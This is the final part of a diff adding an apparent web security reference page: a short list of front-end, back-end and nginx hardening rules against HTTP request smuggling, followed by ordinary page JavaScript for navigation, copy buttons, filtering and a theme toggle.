+<pre><code><span class="ln"><span class="c-cmt"># one reader's rules for both: the front end normalises a request, or refuses it</span></span><span class="ln">- reject a request with both Content-Length and Transfer-Encoding, with either of them twice, or with a Transfer-Encoding that is not exactly "chunked"</span><span class="ln">- reject header names with blanks, underscores or control characters. Do not pass them on</span><span class="ln">- HTTP/2 all the way to the back end. If it must be downgraded, the front end writes the length itself</span><span class="ln"><span class="c-cmt"># the back end</span></span><span class="ln">- read or discard the whole body of every request before the next one, also for files, redirects and errors. Close the connection after a bad request</span><span class="ln">- do not trust a header because "only the proxy sets it": check where the connection comes from</span><span class="ln"><span class="c-cmt"># the configuration</span></span><span class="ln">- nginx: $request_uri, never $uri, in anything sent upstream. No Upgrade passed on where there is no WebSocket</span><span class="ln">- no connection reuse towards a back end that cannot be fixed</span></code></pre>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
